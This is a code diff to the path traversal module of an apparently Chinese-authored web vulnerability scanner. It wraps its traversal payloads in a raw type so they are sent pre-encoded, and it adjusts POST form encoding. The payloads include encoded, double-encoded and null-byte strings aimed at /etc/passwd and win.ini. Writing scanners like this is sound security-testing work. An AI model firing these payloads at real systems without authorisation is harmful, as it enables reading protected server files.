@@ -10,19 +10,19 @@ Author: 火柴 | GitHub: huocai250
 """
 from core.scanner import BaseScanner
 from core.colors import log
-from utils.http import build_url
+from utils.http import Raw, build_url, encode_form
 
 # 穿越绕过变体（聚焦编码/归一化绕过，数量精简）
 TRAVERSALS = [
     "../../../../etc/passwd",
     "....//....//....//etc/passwd",
-    "..%2f..%2f..%2f..%2fetc%2fpasswd",
-    "%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd",
-    "..%252f..%252f..%252fetc%252fpasswd",     # 双重编码
+    Raw("..%2f..%2f..%2f..%2fetc%2fpasswd"),   # 预编码：wire 原样，勿二次编码
+    Raw("%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd"),
+    Raw("..%252f..%252f..%252fetc%252fpasswd"),  # 双重编码（wire 即 %252f）
     "/../../../../etc/passwd",
-    "../../../../etc/passwd%00",               # null 字节截断
+    Raw("../../../../etc/passwd%00"),          # null 字节截断（预编码）
     "..\\..\\..\\..\\windows\\win.ini",
-    "..%5c..%5c..%5cwindows%5cwin.ini",
+    Raw("..%5c..%5c..%5cwindows%5cwin.ini"),
 ]
 
 # 命中即视为读取到受保护文件的证据
@@ -49,10 +49,12 @@ class PathTraversalScanner(BaseScanner):
             test = dict(params)
             test[pname] = payload
             if method == "POST":
-                r = self.post(url, data=test)
+                r = self.post(url, data=encode_form(test),
+                              headers={"Content-Type":
+                                       "application/x-www-form-urlencoded"})
             else:
                 r = self.get(build_url(url, test))
-            if not r or not r.text:
+            if r is None or not r.text:
                 continue
             for sign in SIGNS:
                 if re.search(sign, r.text):
